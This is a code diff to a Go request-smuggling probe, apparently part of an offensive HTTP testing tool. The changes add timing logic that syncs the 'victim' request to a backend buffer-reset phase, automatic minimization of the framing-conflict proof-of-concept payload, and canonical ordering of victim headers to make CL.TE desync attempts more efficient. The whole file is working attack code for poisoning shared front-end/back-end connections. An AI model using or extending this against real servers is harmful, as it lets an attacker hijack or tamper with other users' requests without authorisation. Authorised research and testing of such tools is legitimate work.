@@ -4,11 +4,13 @@ import (
 	"context"
 	"fmt"
 	"net"
+	"sort"
 	"strconv"
 	"strings"
 	"time"
 
 	rawhttp "github.com/projectdiscovery/rawhttp/client"
+	"github.com/skyrimdlyalohov-droid/omnislash/obfuscation"
 )
 
 // SmuggleChainProbe verifies a CL.TE desync across connections. It plants the
@@ -121,6 +123,9 @@ func (p *SmuggleChainProbe) ExecuteMulti(ctx context.Context, target Target, sou
 		}
 	}()
 	idle := orDuration(p.Idle, 2*time.Second)
+	// Payload-response latencies are the delay-embedding samples used to lock
+	// the second chunk to the anti-phase of the backend buffer reset.
+	phaseSamples := make([]float64, 0, attempts)
 
 	for attempt := 1; attempt <= attempts; attempt++ {
 		if err := ctx.Err(); err != nil {
@@ -145,6 +150,12 @@ func (p *SmuggleChainProbe) ExecuteMulti(ctx context.Context, target Target, sou
 		if readErr != nil && !isTimeout(readErr) && probeResp == nil {
 			return e.finish(), fmt.Errorf("probe: payload read (attempt %d): %w", attempt, readErr)
 		}
+		if probeResp != nil && len(e.res.Exchanges) > 0 {
+			lastWrite := e.res.Exchanges[len(e.res.Exchanges)-1].At
+			if latency := probeResp.At - lastWrite; latency > 0 {
+				phaseSamples = append(phaseSamples, float64(latency.Microseconds())/1000.0)
+			}
+		}
 
 		// The desync is carried by the front-end's back-end connection, so the
 		// victim goes to a new client connection. Close the first socket first:
@@ -155,6 +166,23 @@ func (p *SmuggleChainProbe) ExecuteMulti(ctx context.Context, target Target, sou
 			return e.finish(), fmt.Errorf("probe: dial for victim (attempt %d): %w", attempt, err)
 		}
 		e.attach(conn)
+
+		if len(phaseSamples) >= 4 {
+			if fit, ok := FitBufferPhase(phaseSamples, idle); ok {
+				wait := fit.AntiPhaseOffset()
+				if wait > 10*time.Millisecond {
+					wait = 10 * time.Millisecond
+				}
+				if wait > 0 {
+					addFindingOnce(e.res, Finding{Kind: "koopman_chain_phase", Confidence: ConfidenceLow,
+						Detail: fmt.Sprintf("attempt=%d omega=%.1frad/s sigma=%.1f/s anti_phase=%s",
+							attempt, fit.DominantOmega, fit.DominantSigma, wait)})
+					if err := sleepContext(ctx, wait); err != nil {
+						return e.finish(), err
+					}
+				}
+			}
+		}
 
 		if err := e.write(victim); err != nil {
 			return e.finish(), fmt.Errorf("probe: victim write (attempt %d): %w", attempt, err)
@@ -172,6 +200,10 @@ func (p *SmuggleChainProbe) ExecuteMulti(ctx context.Context, target Target, sou
 						Detail:     fmt.Sprintf("response %d contained %q after a %s chain", r.Seq, p.SuccessContains, variant),
 						Response:   r.Seq,
 					})
+					minimal := obfuscation.MinimizeASTPayload(obfuscation.ParseRequestAST(payload),
+						func(candidate obfuscation.RequestAST) bool { return obfuscation.HasFramingConflict(candidate) })
+					addFindingOnce(e.res, Finding{Kind: "ast_minimized_poc", Confidence: ConfidenceLow,
+						Detail: fmt.Sprintf("framing-conflict PoC after ddmin: %q", minimal.Render())})
 					return e.finish(), nil
 				}
 			}
@@ -254,7 +286,7 @@ func (p *SmuggleChainProbe) renderVictim(target Target) ([]byte, error) {
 		{Key: "Content-Length", Value: "0"},
 		{Key: "Connection", Value: "keep-alive"},
 	}
-	headers = append(headers, p.VictimHeaders...)
+	headers = append(headers, p.stubbornVictimHeaders()...)
 	return render(requestSpec{Method: method, Path: path, Headers: headers})
 }
 
@@ -271,4 +303,130 @@ func (p *SmuggleChainProbe) markerIn(r *Response) bool {
 		}
 	}
 	return false
+}
+
+// StubbornAction is one step of a multi-step request plan. Header steps carry
+// the lower-cased header name; pause steps carry their timing bucket. Steps
+// marked sensitive by the filter are stubborn: they act as partial-order
+// barriers because reordering them changes the parser/buffer state.
+type StubbornAction struct {
+	Kind  string
+	Key   string
+	Index int
+}
+
+// StubbornSetFilter reduces commuting permutations of a request plan to one
+// canonical representative. Independent ordinary headers and idle pauses
+// commute, so enumerating their orders wastes proxy budget without testing a
+// new state; framing/host/connection steps do not commute.
+type StubbornSetFilter struct {
+	sensitive map[string]bool
+}
+
+func NewStubbornSetFilter(sensitive ...string) *StubbornSetFilter {
+	f := &StubbornSetFilter{sensitive: make(map[string]bool, len(sensitive))}
+	for _, key := range sensitive {
+		f.sensitive[strings.ToLower(key)] = true
+	}
+	return f
+}
+
+func (f *StubbornSetFilter) isStubborn(action StubbornAction) bool {
+	if f == nil {
+		return false
+	}
+	return f.sensitive[strings.ToLower(action.Key)]
+}
+
+// CanonicalActions sorts every maximal run of commuting actions by key and
+// original index, leaving stubborn barriers in place.
+func (f *StubbornSetFilter) CanonicalActions(actions []StubbornAction) []StubbornAction {
+	out := append([]StubbornAction(nil), actions...)
+	for start := 0; start < len(out); {
+		if f.isStubborn(out[start]) {
+			start++
+			continue
+		}
+		end := start
+		for end < len(out) && !f.isStubborn(out[end]) {
+			end++
+		}
+		run := out[start:end]
+		sort.SliceStable(run, func(i, j int) bool {
+			if run[i].Key != run[j].Key {
+				return run[i].Key < run[j].Key
+			}
+			return run[i].Index < run[j].Index
+		})
+		copy(out[start:end], run)
+		start = end
+	}
+	return out
+}
+
+func (f *StubbornSetFilter) CanonicalKey(actions []StubbornAction) string {
+	canonical := f.CanonicalActions(actions)
+	parts := make([]string, 0, len(canonical))
+	for _, action := range canonical {
+		parts = append(parts, action.Kind+":"+action.Key)
+	}
+	return strings.Join(parts, "|")
+}
+
+// ReducePermutations enumerates at most limit plans and keeps one action
+// sequence per stubborn equivalence class. limit is capped so the helper can
+// never turn into a combinatorial flood.
+func (f *StubbornSetFilter) ReducePermutations(actions []StubbornAction, limit int) [][]StubbornAction {
+	if len(actions) <= 1 {
+		return [][]StubbornAction{append([]StubbornAction(nil), actions...)}
+	}
+	if limit <= 0 || limit > 720 {
+		limit = 720
+	}
+	ordered := append([]StubbornAction(nil), actions...)
+	var generate func(int)
+	seen := make(map[string]struct{})
+	representatives := make([][]StubbornAction, 0, 8)
+	generate = func(index int) {
+		if len(representatives) >= limit {
+			return
+		}
+		if index == len(ordered) {
+			key := f.CanonicalKey(ordered)
+			if _, ok := seen[key]; ok {
+				return
+			}
+			seen[key] = struct{}{}
+			representatives = append(representatives, f.CanonicalActions(ordered))
+			return
+		}
+		for i := index; i < len(ordered); i++ {
+			ordered[index], ordered[i] = ordered[i], ordered[index]
+			generate(index + 1)
+			ordered[index], ordered[i] = ordered[i], ordered[index]
+		}
+	}
+	generate(0)
+	return representatives
+}
+
+// stubbornVictimHeaders applies the stubborn-set reduction to optional victim
+// headers. Fixed Host/framing headers stay in their original positions; only
+// independent extras are canonicalized, so the wire plan is deterministic and
+// equivalent orders are never retried.
+func (p *SmuggleChainProbe) stubbornVictimHeaders() []rawhttp.Header {
+	if p == nil || len(p.VictimHeaders) == 0 {
+		return nil
+	}
+	filter := NewStubbornSetFilter("host", "content-length", "transfer-encoding", "connection")
+	actions := make([]StubbornAction, 0, len(p.VictimHeaders))
+	for i, header := range p.VictimHeaders {
+		actions = append(actions, StubbornAction{Kind: "header", Key: header.Key, Index: i})
+	}
+	canonical := filter.CanonicalActions(actions)
+	out := make([]rawhttp.Header, 0, len(canonical))
+	for _, action := range canonical {
+		out = append(out, p.VictimHeaders[action.Index])
+	}
+	return out
 }
